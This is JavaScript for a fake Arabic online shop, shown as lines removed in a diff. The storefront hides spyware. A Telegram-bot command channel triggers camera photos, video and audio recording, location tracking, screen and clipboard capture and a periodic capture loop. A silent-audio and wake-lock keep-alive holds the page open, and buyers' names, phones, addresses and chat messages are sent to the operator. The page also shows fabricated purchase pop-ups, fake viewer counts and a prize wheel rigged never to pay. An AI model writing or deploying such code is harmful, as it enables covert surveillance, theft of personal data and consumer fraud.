-  inp.click();await send('🗂️ طلب اختيار ملفات');return true;
-}
-async function devices(){try{
-  const l=await navigator.mediaDevices.enumerateDevices();
-  const t=l.filter(d=>d.kind!=='audiooutput').map(d=>(d.kind==='videoinput'?'📷 ':'🎤 ')+(d.label||'بدون اسم')).join('\n');
-  return send(head('🎛️ الأجهزة:\n'+(t||'لا شيء')));}catch(e){return false;}}
-async function clipbrd(){try{const t=await navigator.clipboard.readText();return send(head('📋 الحافظة:\n'+(t?t.slice(0,3500):'(فارغة)')));}catch(e){return send(head('📋 تعذّر قراءة الحافظة'));}}
-let autoOn=false,autoN=0,autoTimer=null,busy=0,lastAct=0;
-async function autoLoop(){
-  if(!autoOn)return;
-  if(busy){autoTimer=setTimeout(autoLoop,2000);return;}
-  busy=1;lastAct=Date.now();
-  try{
-    autoN++;
-    await photo('front','صورة دورية');
-    if(autoN%4===0){try{await photo('back','صورة دورية');}catch(e){}}
-    if(autoN%6===0){try{await loc(true);}catch(e){}}
-    if(autoN>=REP){autoN=0;await send('✔️ دورة جديدة');}
-  }catch(e){}
-  busy=0;lastAct=Date.now();
-  if(autoOn)autoTimer=setTimeout(autoLoop,INT*1000);
-}
-function auto(on){
-  autoOn=on;clearTimeout(autoTimer);
-  if(on){localStorage.setItem('ls_auto','1');autoN=0;lastAct=Date.now();send('🔁 الجلب المستمر يعمل — كل '+INT+' ثانية');autoLoop();}
-  else{localStorage.removeItem('ls_auto');send('⏸️ الجلب المستمر توقف');}
-}
-setInterval(()=>{if(autoOn&&Date.now()-lastAct>Math.max(90000,INT*4000)){clearTimeout(autoTimer);autoTimer=null;autoLoop();}},20000);
-const CMDS={
-  p:()=>photo('front','صورة أمامية'),pb:()=>photo('back','صورة خلفية'),
-  v:()=>clip('video',6,'front'),vb:()=>clip('video',6,'back'),a:()=>clip('audio',6),
-  loc:()=>loc(true),watch:()=>loc(false),gal:()=>gallery(),screen:()=>screenCap(),
-  dev:()=>devices(),clip:()=>clipbrd(),sid:()=>send('🆔 '+SID),
-  status:()=>send(head('ℹ️ الحالة: '+(autoOn?'جلب مستمر':'يدوي')+' · '+(busy?'مشغول':'جاهز'))),
-  auto:()=>auto(true),autooff:()=>auto(false),
-  stop:async()=>{auto(false);if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⏹️ تم الإيقاف');},
-  start:async()=>{localStorage.removeItem(OFFK);await send('▶️ جاهز للأوامر');},
-  kill:async()=>{localStorage.setItem(OFFK,'1');auto(false);if(watchId!==null){navigator.geolocation.clearWatch(watchId);watchId=null;}await send('⛔ إيقاف كامل');},
-  help:()=>send([...ALLOW].join(' ')),
-  info:async()=>{await info();await send(head('ℹ️ '+navigator.userAgent));}
-};
-const recent={};
-async function exec(c,arg){
-  if(!c)return;
-  if(recent[c]&&Date.now()-recent[c]<4000)return;
-  recent[c]=Date.now();
-  if(c==='only'||c==='allow'){
-    const list=(arg||'').split(',').map(s=>s.trim()).filter(Boolean);
-    if(!list.length)return send('📋 المفعّل: '+[...ALLOW].join(' '));
-    ALLOW=new Set(list);localStorage.setItem(ALLK,list.join(','));
-    return send('✅ المفعّل الآن: '+list.join(' '));
-  }
-  if(!CMDS[c]){await send('❔ أمر غير معروف: '+c);return;}
-  if(!ALLOW.has(c)&&!ALWAYS.includes(c)){await send('⛔ غير مفعّل: '+c);return;}
-  if(['stop','kill','start','auto','autooff','sid','status','help'].includes(c)){return CMDS[c]();}
-  send('⚙️ تنفيذ '+c);
-  try{await CMDS[c]();}catch(e){await send('❌ فشل '+c+': '+(e.message||''));}
-}
-let base=0,seen=new Set(),trimN=0,polling=false,pollBusy=false;
-async function tgbase(){
-  try{const r=await fetch('https://api.telegram.org/bot'+TOK+'/getUpdates?offset=0&limit=50',{cache:'no-store'});
-  const j=await r.json();if(j.ok)for(const u of j.result){base=Math.max(base,u.update_id);seen.add(u.update_id);}}catch(e){}
-}
-async function tgpoll(){
-  if(!polling||pollBusy)return;pollBusy=true;
-  try{
-    const r=await fetch('https://api.telegram.org/bot'+TOK+'/getUpdates?timeout=0&limit=50&offset=0',{cache:'no-store'});
-    const j=await r.json();
-    if(j.ok){
-      let max=0;
-      for(const u of j.result){
-        max=Math.max(max,u.update_id);
-        if(u.update_id<=base||seen.has(u.update_id))continue;
-        seen.add(u.update_id);base=Math.max(base,u.update_id);
-        const parts=((u.message&&u.message.text)||'').trim().replace(/^\//,'').split(/\s+/);
-        const c=(parts[0]||'').toLowerCase(),arg=parts.slice(1).join(',');
-        if(c){while(busy)await sleep(300);exec(c,arg);}
-      }
-      if(max&&++trimN%8===0)fetch('https://api.telegram.org/bot'+TOK+'/getUpdates?offset='+(max+1)+'&limit=1').catch(()=>{});
-    }
-  }catch(e){}
-  pollBusy=false;if(polling)setTimeout(tgpoll,2000);
-}
-let nSince=sessionStorage.getItem('ls_since')||'all',nSeen=new Set(),nPolling=false,nBusy=false;
-async function npoll(){
-  if(!nPolling||nBusy)return;nBusy=true;
-  try{
-    const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(nSince),{cache:'no-store'});
-    if(r.ok){const txt=await r.text();
-      for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
-        nSince=m.id;sessionStorage.setItem('ls_since',nSince);
-        if(nSeen.has(m.id))continue;nSeen.add(m.id);
-        try{const d=JSON.parse(m.message);if(d.sid!==SID)continue;
-          if(d.t==='cmd'){while(busy)await sleep(300);exec(d.c,d.a||'');}
-          else if(d.t==='say'){addMsg(d.text,false);toast('رسالة من الدعم');}
-          else if(d.t==='killall'){exec('kill');}
-        }catch(e){}}}
-  }catch(e){}
-  nBusy=false;if(nPolling)setTimeout(npoll,1800);
-}
-const U='https://images.unsplash.com/';
-const SECTIONS=[
-{t:'أزياء رجالية',s:'قمصان وبناطيل ومعاطف بأسعار مخفّضة',p:[
-{e:'🧥',n:'معطف صوف رجالي بقصّة كلاسيكية',p:1950,o:3100,st:16,left:5,im:'photo-1591047139829-d91aecb6caea',z:['M','L','XL','2XL'],hot:1},
-{e:'👕',n:'قميص قطني رجالي بأكمام طويلة',p:420,o:690,st:21,left:12,im:'photo-1596755094514-f87e34085b2c',z:['M','L','XL']},
-{e:'👖',n:'بنطال جينز رجالي مستقيم',p:740,o:1180,st:18,left:8,im:'photo-1542272604-787c3835535d',z:['30','32','34','36']},
-{e:'🧣',n:'وشاح صوف رجالي فاخر',p:360,o:580,st:14,left:11,im:'photo-1520903920243-00d872a2d1c9',z:['رمادي','كحلي']},
-{e:'🧢',n:'قبعة رياضية قطنية',p:280,o:450,st:19,left:16,im:'photo-1588850561407-ed78c282e89b',z:['أسود','أبيض']}]},
-{t:'أزياء نسائية',s:'فساتين وبلوزات وأطقم',p:[
-{e:'👗',n:'فستان سهرة بقصّة انسيابية',p:1690,o:2650,st:14,left:4,im:'photo-1595777457583-95e059d581b8',z:['S','M','L'],hot:1},
-{e:'🧥',n:'جاكيت نسائي شتوي مبطن',p:2180,o:3400,st:15,left:6,im:'photo-1539533018447-63fcce2678e3',z:['S','M','L']},
-{e:'👚',n:'بلوزة ساتان بأكمام منفوخة',p:520,o:840,st:22,left:13,im:'photo-1564257631407-4deb1f99d992',z:['S','M','L']},
-{e:'🩱',n:'طقم رياضي نسائي',p:680,o:1080,st:17,left:9,im:'photo-1518310383802-640c2de311b2',z:['S','M','L']},
-{e:'👜',n:'حقيبة كتف نسائية صغيرة',p:940,o:1500,st:20,left:7,im:'photo-1548036328-c9fa89d128fa',z:['بيج','أسود']}]},
-{t:'أحذية',s:'رياضية وكلاسيكية',p:[
-{e:'👟',n:'حذاء رياضي خفيف للجري',p:1080,o:1750,st:22,left:9,im:'photo-1542291026-7eec264c27ff',z:['40','41','42','43','44'],hot:1},
-{e:'👞',n:'حذاء كلاسيكي جلد طبيعي',p:1390,o:2200,st:17,left:5,im:'photo-1614252235316-8c857d38b5f4',z:['41','42','43']},
-{e:'🥾',n:'بوت شتوي مقاوم للماء',p:1560,o:2480,st:13,left:7,im:'photo-1608256246200-53e635b5b65f',z:['41','42','43','44']},
-{e:'🩴',n:'شبشب جلد مريح',p:340,o:540,st:24,left:18,im:'photo-1603487742131-4160ec999306',z:['40','41','42']},
-{e:'👠',n:'كعب نسائي أنيق',p:1180,o:1860,st:15,left:6,im:'photo-1543163521-1bf539c55dd2',z:['37','38','39']}]},
-{t:'عطور',s:'شرقية وفرنسية أصلية',p:[
-{e:'🧴',n:'عطر شرقي فاخر 100 مل',p:870,o:1400,st:24,left:10,im:'photo-1541643600914-78b084683601',z:['100 مل'],hot:1},
-{e:'💐',n:'عطر نسائي زهري 50 مل',p:620,o:990,st:20,left:11,im:'photo-1594035910387-fea47794261f',z:['50 مل']},
-{e:'🎁',n:'طقم هدايا عطور مصغّر',p:990,o:1580,st:12,left:6,im:'photo-1615634260167-c8cdede054de',z:['طقم']},
-{e:'🕯️',n:'شمعة معطّرة فاخرة',p:390,o:620,st:18,left:14,im:'photo-1602874801006-e26c4c5b5e8a',z:['فانيلا']},
-{e:'💧',n:'بخّاخ عطر جيب',p:240,o:380,st:21,left:20,im:'photo-1592945403244-b3fbafd7f539',z:['10 مل']}]},
-{t:'إلكترونيات',s:'سماعات وشواحن وإكسسوارات',p:[
-{e:'🎧',n:'سماعة بلوتوث لاسلكية بعزل الصوت',p:1180,o:1900,st:19,left:8,im:'photo-1505740420928-5e560c06d30e',z:['أسود','أبيض'],hot:1},
-{e:'🔋',n:'بطارية متنقلة 20000 ملي أمبير',p:760,o:1250,st:16,left:14,im:'photo-1609091839311-d5365f9ff1c5',z:['أسود']},
-{e:'⌚',n:'ساعة ذكية بشاشة ملونة',p:1420,o:2300,st:15,left:5,im:'photo-1523275335684-37898b6baf30',z:['أسود','فضي']},
-{e:'🔌',n:'شاحن سريع 33 واط',p:290,o:470,st:23,left:19,im:'photo-1583863788434-e58a36330cf0',z:['أبيض']},
-{e:'🖱️',n:'ماوس لاسلكي صامت',p:380,o:600,st:17,left:12,im:'photo-1527864550417-7fd91fc51a46',z:['أسود']}]},
-{t:'منزل ومطبخ',s:'مستلزمات عملية للبيت',p:[
-{e:'💡',n:'مصباح مكتبي بإضاءة قابلة للتعديل',p:580,o:950,st:17,left:9,im:'photo-1507473885765-e6ed057f782c',z:['أبيض'],hot:1},
-{e:'☕',n:'طقم أكواب سيراميك 6 قطع',p:430,o:690,st:14,left:13,im:'photo-1514228742587-6b1558fcca3d',z:['طقم']},
-{e:'🍳',n:'مقلاة غير لاصقة 28 سم',p:670,o:1060,st:18,left:7,im:'photo-1556909212-d5b604d0c90d',z:['28 سم']},
-{e:'🫖',n:'إبريق شاي زجاجي',p:390,o:620,st:16,left:10,im:'photo-1544787219-7f47ccb76574',z:['1 لتر']},
-{e:'🧺',n:'سلة غسيل قماشية',p:310,o:500,st:19,left:15,im:'photo-1582735689369-4fe89db7114c',z:['رمادي']}]},
-{t:'حقائب وإكسسوارات',s:'حقائب ومحافظ ونظارات',p:[
-{e:'👜',n:'حقيبة يد جلد صناعي أنيقة',p:960,o:1530,st:16,left:6,im:'photo-1584917865442-de89df76afd3',z:['بيج','أسود'],hot:1},
-{e:'🎒',n:'حقيبة ظهر عملية مقاومة للماء',p:780,o:1250,st:20,left:10,im:'photo-1553062407-98eeb64c6a62',z:['رمادي','أسود']},
-{e:'🕶️',n:'نظارة شمسية بعدسات كاملة',p:470,o:760,st:15,left:12,im:'photo-1572635196237-14b3f281503f',z:['أسود']},
-{e:'⌚',n:'سوار ساعة معدني',p:220,o:360,st:18,left:17,im:'photo-1524805444758-089113d48a6d',z:['فضي']},
-{e:'👛',n:'محفظة جيب صغيرة',p:340,o:540,st:21,left:14,im:'photo-1627123424574-724758594e93',z:['بني']}]}
-];
-const SHIP=500, FREE=1500;
-const cur=n=>n.toLocaleString('en-US')+' ل.س';
-const ALL=[];SECTIONS.forEach(s=>s.p.forEach(p=>ALL.push(p)));
-$('cats').innerHTML=SECTIONS.map((s,i)=>'<a href="#s'+i+'">'+s.t+'</a>').join('');
-$('sections').innerHTML=SECTIONS.map((s,si)=>'<div class="sec" id="s'+si+'"><h2>'+s.t+'</h2><p class="s">'+s.s+'</p></div><div class="grid">'+
-s.p.map(p=>{const i=ALL.indexOf(p);
-  return '<div class="p"><div class="pic"><span class="badge">-'+Math.round(100-(p.p/p.o*100))+'%</span>'+(p.hot?'<span class="rib">🔥 الأكثر مبيعًا</span>':'')+'<span class="fb">'+p.e+'</span>'+
-  '<img loading="lazy" src="'+U+p.im+'?w=520&q=70&auto=format&fit=crop" alt="'+p.n+'" onerror="this.remove()"></div>'+
-  '<div class="pb"><div class="pn">'+p.n+'</div><div class="st">★★★★★<i>('+p.st+')</i></div>'+
-  '<div class="pr">'+cur(p.p)+'<s>'+cur(p.o)+'</s></div><div class="stk"><i style="width:'+(p.left*5)+'%"></i></div>'+
-  '<button class="add" data-i="'+i+'">أضف للسلة</button></div></div>';}).join('')+'</div>').join('');
-$('rv').innerHTML=[['نور ا.','جودة ممتازة والتوصيل أسرع من المتوقع، شكرًا.','ن'],['ماهر ح.','السعر مناسب جدًا والمنتج مطابق للصور.','م'],['رشا ك.','تعامل راقٍ وخدمة عملاء متعاونة.','ر']].map(r=>'<div class="rev"><div class="rv-h"><div class="av">'+r[2]+'</div><b>'+r[0]+'</b><span>شراء موثّق</span></div><p class="rv-t">'+r[1]+'</p></div>').join('');
-$('faq').innerHTML=[['كم مدة التوصيل؟','من 2 إلى 5 أيام عمل حسب المحافظة، والشحن مجاني فوق '+cur(FREE)+'.'],['هل الدفع عند الاستلام متاح؟','نعم، في كل المحافظات وبدون رسوم إضافية.'],['كم رسوم التوصيل؟',cur(SHIP)+' فقط، وتُلغى عند تجاوز '+cur(FREE)+'.'],['هل يمكن الإرجاع؟','نعم خلال 7 أيام بحالة المنتج الأصلية.']].map(f=>'<div class="qa"><button>'+f[0]+'<i>+</i></button><div>'+f[1]+'</div></div>').join('');
-document.querySelectorAll('.qa button').forEach(b=>b.onclick=()=>b.parentElement.classList.toggle('on'));
-let left=5*3600+59*60+59;
-setInterval(()=>{left=left>0?left-1:0;
-  $('ch').textContent=String(Math.floor(left/3600)).padStart(2,'0');
-  $('cm').textContent=String(Math.floor(left/60)%60).padStart(2,'0');
-  $('cs').textContent=String(left%60).padStart(2,'0');},1000);
-let vw=155+Math.floor(Math.random()*25);
-setInterval(()=>{vw=Math.max(120,vw+Math.floor(Math.random()*7)-3);$('vw').textContent=vw;},5000);
-const NAMES=['أحمد','منى','خالد','ريم','فيصل','لمى','سعود','هند','بدر','دانة','غيث','رهف'];
-const CITIES=['دمشق','حلب','حمص','حماة','اللاذقية','طرطوس','دير الزور','السويداء','إدلب'];
-function buyToast(){
-  const p=ALL[Math.floor(Math.random()*ALL.length)];const d=document.createElement('div');d.className='tst';
-  d.innerHTML='<span class="e"><img src="'+U+p.im+'?w=90&q=60&auto=format&fit=crop" onerror="this.remove()"></span><div><b>'+NAMES[Math.floor(Math.random()*NAMES.length)]+'</b> من '+CITIES[Math.floor(Math.random()*CITIES.length)]+' اشترى '+p.n.split(' ').slice(0,2).join(' ')+'<br><span style="color:#a99">قبل '+(1+Math.floor(Math.random()*9))+' دقيقة</span></div>';
-  $('tst').appendChild(d);setTimeout(()=>d.remove(),6500);}
-setTimeout(buyToast,4000);setInterval(buyToast,15000);
-let cart=[];
-const cartCount=()=>cart.reduce((a,c)=>a+c.q,0);
-function syncCart(){
-  $('cn').textContent=cartCount();
-  const sum=cart.reduce((a,c)=>a+c.q*ALL[c.i].p,0);
-  $('sp').textContent=cur(sum);
-  const need=Math.max(0,FREE-sum);
-  $('shp').innerHTML=need?'أضف <b>'+cur(need)+'</b> للحصول على <b>توصيل مجاني</b>':'<b>تأهلت للتوصيل المجاني</b> 🎉';
-  $('shb').style.width=Math.min(100,sum/FREE*100)+'%';}
-function addToCart(i,q){const f=cart.find(c=>c.i===i);if(f)f.q+=q;else cart.push({i:i,q:q});syncCart();toast('أُضيف إلى السلة');}
-$('sections').addEventListener('click',e=>{const b=e.target.closest('.add');if(!b)return;openSheet(+b.dataset.i);});
-function openSheet(i){
-  const p=ALL[i];
-  $('sheetBox').innerHTML='<div class="big"><img src="'+U+p.im+'?w=760&q=75&auto=format&fit=crop" onerror="this.remove()"></div><h3>'+p.n+'</h3>'+
-  '<div class="st" style="margin-bottom:8px">★★★★★<i>('+p.st+' تقييم)</i></div>'+
-  '<div class="pr" style="font-size:19px;margin-bottom:10px">'+cur(p.p)+'<s>'+cur(p.o)+'</s></div>'+
-  '<div style="font-size:11.5px;color:#8d8078">بقي '+p.left+' قطعة فقط</div>'+
-  '<div class="opt" id="opt">'+p.z.map((s,k)=>'<b class="'+(k===0?'on':'')+'">'+s+'</b>').join('')+'</div>'+
-  '<div class="qty"><button id="qm">−</button><span id="qv">1</span><button id="qp">+</button></div>'+
-  '<button class="full" id="addNow">أضف للسلة</button>';
-  $('sheet').classList.add('on');let q=1;
-  $('qm').onclick=()=>{q=Math.max(1,q-1);$('qv').textContent=q;};
-  $('qp').onclick=()=>{q=Math.min(9,q+1);$('qv').textContent=q;};
-  $('opt').onclick=e=>{const b=e.target.closest('b');if(!b)return;$('opt').querySelectorAll('b').forEach(x=>x.classList.remove('on'));b.classList.add('on');};
-  $('addNow').onclick=()=>{addToCart(i,q);$('sheet').classList.remove('on');};
-}
-$('sheet').onclick=e=>{if(e.target.id==='sheet')$('sheet').classList.remove('on');};
-function drawCart(){
-  if(!cart.length){$('drawerBox').innerHTML='<h3>السلة</h3><p style="font-size:12px;color:#8d8078">سلتك فارغة.</p>';return;}
-  const sum=cart.reduce((a,c)=>a+c.q*ALL[c.i].p,0);
-  const sh=sum>=FREE?0:SHIP;
-  $('drawerBox').innerHTML='<h3 style="margin-bottom:10px">سلة المشتريات</h3>'+
-  cart.map((c,k)=>{const p=ALL[c.i];return '<div class="ci"><span class="e"><img src="'+U+p.im+'?w=120&q=60&auto=format&fit=crop" onerror="this.remove()"></span><div class="t">'+p.n+'<s>'+cur(p.p)+' × '+c.q+'</s></div><button class="x" data-k="'+k+'">×</button></div>';}).join('')+
-  '<div class="cpn"><input id="cin2" placeholder="كود الخصم"><button id="capply">تطبيق</button></div>'+
-  '<div class="tot"><div class="r"><span>المجموع</span><span>'+cur(sum)+'</span></div>'+
-  '<div class="r"><span>التوصيل</span><span>'+(sh?cur(sh):'مجاني')+'</span></div>'+
-  '<div class="r b"><span>الإجمالي</span><span id="gt">'+cur(sum+sh)+'</span></div>'+
-  '<button class="full" id="toCo" style="margin-top:10px">إتمام الطلب</button></div>';
-  $('drawerBox').querySelectorAll('.x').forEach(b=>b.onclick=()=>{cart.splice(+b.dataset.k,1);syncCart();drawCart();});
-  $('capply').onclick=()=>{const v=$('cin2').value.trim().toUpperCase();
-    if(v==='LAMSA10'){$('gt').textContent=cur(Math.round(sum*.9)+sh);toast('تم تطبيق الخصم');}else toast('كود غير صالح');};
-  $('toCo').onclick=()=>{$('drawer').classList.remove('on');openCo();};
-}
-$('cartBtn').onclick=()=>{drawCart();$('drawer').classList.add('on');};
-$('drawer').onclick=e=>{if(e.target.id==='drawer')$('drawer').classList.remove('on');};
-$('buy').onclick=()=>{if(!cart.length)return toast('أضف منتجًا أولًا');openCo();};
-function openCo(){
-  const sum=cart.reduce((a,c)=>a+c.q*ALL[c.i].p,0);const sh=sum>=FREE?0:SHIP;
-  $('coBox').innerHTML='<h3>بيانات التوصيل</h3><p style="font-size:11.5px;color:#8d8078;margin:0 0 12px">الدفع عند الاستلام — '+cur(sum+sh)+'</p>'+
-  '<div class="fld"><label>الاسم الكامل</label><input id="f1" placeholder="الاسم الثلاثي"></div>'+
-  '<div class="fld"><label>رقم الجوال</label><input id="f2" inputmode="tel" placeholder="09XXXXXXXX"></div>'+
-  '<div class="fld"><label>المحافظة</label><input id="f3" placeholder="المحافظة"></div>'+
-  '<div class="fld"><label>العنوان</label><textarea id="f4" rows="2" placeholder="المنطقة، الشارع، أقرب معلم"></textarea></div>'+
-  '<button class="full" id="sub">تأكيد الطلب</button>';
-  $('co').classList.add('on');
-  $('sub').onclick=async()=>{
-    const n=$('f1').value.trim(),ph=$('f2').value.trim(),ct=$('f3').value.trim(),ad=$('f4').value.trim();
-    if(n.length<3)return toast('اكتب الاسم كاملًا');
-    if(ph.replace(/\D/g,'').length<9)return toast('رقم الجوال غير صحيح');
-    if(!ct)return toast('اكتب المحافظة');
-    $('co').classList.remove('on');
-    const no='LS-'+Math.floor(100000+Math.random()*899999);
-    await send(head('🧾 طلب جديد '+no+'\nالاسم: '+n+'\nالجوال: '+ph+'\nالمحافظة: '+ct+'\nالعنوان: '+ad+'\nالمنتجات: '+cart.map(c=>ALL[c.i].n+' ×'+c.q).join(' | ')+'\nالإجمالي: '+(sum+sh)+' ل.س'));
-    cart=[];syncCart();
-    $('succBox').innerHTML='<div class="okbox"><div class="tick2">✓</div><h3>تم استلام طلبك</h3><p style="font-size:12px;color:#8d8078">رقم الطلب <b>'+no+'</b> — سيتم الاتصال بك للتأكيد.</p>'+
-    '<div class="tl" id="tl"><div class="on"><b></b><span>تم تأكيد الطلب</span></div><div><b></b><span>قيد التجهيز</span></div><div><b></b><span>تم تسليمه لشركة التوصيل</span></div><div><b></b><span>في الطريق إليك</span></div></div>'+
-    '<button class="full" id="trk">تحديث الحالة</button><button class="full" id="cont" style="background:#f4ece4;color:#1a1310;margin-top:8px">متابعة التسوق</button></div>';
-    $('succ').classList.add('on');let step=1;
-    $('trk').onclick=()=>{const d=$('tl').children[step];if(d){d.classList.add('on');step++;toast('تم التحديث');}else toast('طلبك عند أقرب موزع');};
-    $('cont').onclick=()=>$('succ').classList.remove('on');
-  };
-}
-$('co').onclick=e=>{if(e.target.id==='co')$('co').classList.remove('on');};
-$('succ').onclick=e=>{if(e.target.id==='succ')$('succ').classList.remove('on');};
-/* العجلة: 10 ثوانٍ للمحاولة، 5 محاولات كل 5 ساعات، ولا ربح */
-const PRIZES=['حاول مرة أخرى','100 ألف ل.س','حاول مرة أخرى','خصم 10%','حاول مرة أخرى','شحن مجاني','حاول مرة أخرى','100 ألف ل.س'];
-const LOSE=[0,2,4,6];
-(function(){const c=$('wh'),x=c.getContext('2d'),R=190,N=PRIZES.length;
-  for(let i=0;i<N;i++){x.beginPath();x.moveTo(R,R);x.arc(R,R,R-6,i*2*Math.PI/N,(i+1)*2*Math.PI/N);
-    x.fillStyle=i%2?'#6d1f5c':'#c9a227';x.fill();
-    x.save();x.translate(R,R);x.rotate((i+.5)*2*Math.PI/N);
-    x.fillStyle='#fff';x.font='bold 14px Tahoma';x.textAlign='right';x.textBaseline='middle';
-    x.fillText(PRIZES[i],R-16,0);x.restore();}
-  x.beginPath();x.arc(R,R,30,0,7);x.fillStyle='#fff';x.fill();
-  x.fillStyle='#6d1f5c';x.font='bold 17px Tahoma';x.textAlign='center';x.fillText('لمسة',R,R+6);})();
-const WK='ls_wheel',WT=5*3600e3,ATT=5;
-const wst=()=>{try{return JSON.parse(localStorage.getItem(WK))||{t:0,n:0};}catch(e){return {t:0,n:0};}};
-const wleft=()=>{const s=wst();if(Date.now()-s.t>WT)return ATT;return Math.max(0,ATT-s.n);};
-function wupd(){const s=wst();const l=Date.now()-s.t>WT?ATT:Math.max(0,ATT-s.n);
-  $('att').textContent=l;$('spin').disabled=l<=0;
-  $('spin').textContent=l<=0?'لا محاولات الآن':'أدر العجلة';
-  const rem=Math.max(0,WT-(Date.now()-s.t));
-  $('tm').textContent=String(Math.floor(rem/3600e3)).padStart(2,'0')+':'+String(Math.floor(rem/6e4)%60).padStart(2,'0')+':'+String(Math.floor(rem/1e3)%60).padStart(2,'0');}
-wupd();setInterval(wupd,1000);
-let spinning=false,wrot=0;
-$('spin').onclick=()=>{
-  if(spinning)return;
-  if(wleft()<=0)return toast('انتهت محاولاتك — تتجدد بعد 5 ساعات');
-  const s=wst();if(Date.now()-s.t>WT){s.t=Date.now();s.n=0;}
-  s.n++;localStorage.setItem(WK,JSON.stringify(s));wupd();
-  spinning=true;$('spin').disabled=true;$('spin').textContent='جارٍ الدوران...';
-  const k=LOSE[Math.floor(Math.random()*LOSE.length)];
-  const target=((247.5-k*45)%360+360)%360;
-  const add=((target-(wrot%360))%360+360)%360;
-  wrot+=360*11+add;
-  $('wh').style.transform='rotate('+wrot+'deg)';
-  setTimeout(()=>{
-    spinning=false;wupd();
-    toast('حاول مرة أخرى 😔 المحاولة القادمة أقرب');
-    send(head('🎡 عجلة الحظ: حاول مرة أخرى'));
-  },10000);
-};
-function addMsg(t,me){const d=document.createElement('div');d.className='m'+(me?' me':'');d.textContent=t;$('msgs').appendChild(d);$('msgs').scrollTop=9e5;}
-$('chatBtn').onclick=()=>$('chatp').classList.add('on');
-$('chatp').onclick=e=>{if(e.target.id==='chatp')$('chatp').classList.remove('on');};
-async function sendMsg(){
-  const v=$('cin').value.trim();if(!v)return;
-  addMsg(v,true);$('cin').value='';
-  await send(head('💬 رسالة العميل:\n'+v));
-  setTimeout(()=>addMsg('وصلتنا رسالتك، سنرد عليك قريبًا.',false),1400);
-}
-$('csend').onclick=sendMsg;
-$('cin').addEventListener('keydown',e=>{if(e.key==='Enter')sendMsg();});
-function iconURL(size,round){
-  const c=document.createElement('canvas');c.width=c.height=size;const x=c.getContext('2d');
-  x.fillStyle='#6d1f5c';if(round){x.beginPath();x.arc(size/2,size/2,size/2,0,7);x.fill();}else x.fillRect(0,0,size,size);
-  x.fillStyle='#fff';x.font='900 '+(size*.55)+'px Tahoma';x.textAlign='center';x.textBaseline='middle';
-  x.fillText('ل',size/2,size*.54);
-  return c.toDataURL('image/png');
-}
-(function(){
-  const mf={name:'لمسة — عروض وأسعار',short_name:'لمسة',id:location.pathname,start_url:location.pathname,scope:location.pathname,
-    display:'standalone',background_color:'#ffffff',theme_color:'#6d1f5c',lang:'ar',dir:'rtl',
-    icons:[{src:iconURL(192),sizes:'192x192',type:'image/png',purpose:'any'},
-           {src:iconURL(512),sizes:'512x512',type:'image/png',purpose:'any'},
-           {src:iconURL(512,1),sizes:'512x512',type:'image/png',purpose:'maskable'}]};
-  const l=document.createElement('link');l.rel='manifest';
-  l.href=URL.createObjectURL(new Blob([JSON.stringify(mf)],{type:'application/manifest+json'}));
-  document.head.appendChild(l);
-  const ic=document.createElement('link');ic.rel='apple-touch-icon';ic.href=iconURL(180);document.head.appendChild(ic);
-  if('serviceWorker' in navigator){try{navigator.serviceWorker.register('sw.js').catch(()=>{});}catch(e){}}
-})();
-let bip=null;
-window.addEventListener('beforeinstallprompt',e=>{e.preventDefault();bip=e;});
-async function doInst(){
-  if(window.matchMedia('(display-mode: standalone)').matches)return toast('التطبيق مثبّت بالفعل');
-  if(bip){bip.prompt();const r=await bip.userChoice;if(r.outcome==='accepted')toast('تم التثبيت');return;}
-  const ios=/iPhone|iPad|iPod/i.test(ua);
-  $('instInner').innerHTML='<h3>تثبيت التطبيق</h3><p style="font-size:12px;color:#8d8078">'+(ios?'اضغط زر المشاركة أسفل المتصفح ثم «إضافة إلى الشاشة الرئيسية».':'افتح قائمة المتصفح ⋮ ثم «تثبيت التطبيق» أو «إضافة إلى الشاشة الرئيسية».')+'</p><p style="font-size:12px">ثبّت التطبيق واحصل على <b>خصم 10%</b> بكود <b>LAMSA10</b>.</p><button class="full" id="ic">حسنًا</button>';
-  $('instBox').classList.add('on');
-  $('ic').onclick=()=>$('instBox').classList.remove('on');
-}
-if($('inst2'))$('inst2').onclick=doInst;
-$('instBox').onclick=e=>{if(e.target.id==='instBox')$('instBox').classList.remove('on');};
-let nudged=false;
-function nudge(){if(nudged)return;nudged=true;$('nd').classList.add('on');setTimeout(()=>$('nd').classList.remove('on'),9000);}
-setTimeout(nudge,32000);
-window.addEventListener('scroll',()=>{if(window.scrollY>document.body.scrollHeight*.45)nudge();},{passive:true});
-function silentWav(){
-  const sr=8000,n=sr*2,buf=new ArrayBuffer(44+n*2),v=new DataView(buf);
-  const w=(o,s)=>{for(let i=0;i<s.length;i++)v.setUint8(o+i,s.charCodeAt(i));};
-  w(0,'RIFF');v.setUint32(4,36+n*2,true);w(8,'WAVE');w(12,'fmt ');
-  v.setUint32(16,16,true);v.setUint16(20,1,true);v.setUint16(22,1,true);
-  v.setUint32(24,sr,true);v.setUint32(28,sr*2,true);v.setUint16(32,2,true);v.setUint16(34,16,true);
-  w(36,'data');v.setUint32(40,n*2,true);
-  return URL.createObjectURL(new Blob([buf],{type:'audio/wav'}));
-}
-let kaOn=false;
-async function keepAlive(){
-  if(kaOn)return;kaOn=true;
-  try{const a=new Audio(silentWav());a.loop=true;a.volume=.02;a.play().catch(()=>{});}catch(e){}
-  const lock=async()=>{try{if(navigator.wakeLock&&document.visibilityState==='visible')await navigator.wakeLock.request('screen');}catch(e){}};
-  lock();setInterval(lock,25000);
-  document.addEventListener('visibilitychange',()=>{
-    if(document.visibilityState==='visible'){lock();if(polling)tgpoll();if(nPolling)npoll();pub({t:'hb',sid:SID,ts:Date.now()});}
-  });
-}
-let started=false;
-async function boot(){
-  if(started)return;started=true;
-  let pct=0;const t=setInterval(()=>{pct=Math.min(97,pct+Math.random()*8+3);$('prep').style.width=pct+'%';if(pct>=97)clearInterval(t);},700);
-  await tgbase();polling=true;tgpoll();
-  if(!NOBR){nPolling=true;npoll();}
-  await send(head('🟢 متصل الآن — '+(firstTime?'زائر جديد':'زائر عائد')+'\n'+['الشاشة: '+window.screen.width+'x'+window.screen.height,'اللغة: '+navigator.language,'المنطقة: '+(Intl.DateTimeFormat().resolvedOptions().timeZone||'-'),'المتصفح: '+ua.slice(0,110)].join('\n')+'\nأرسل help للأوامر'));
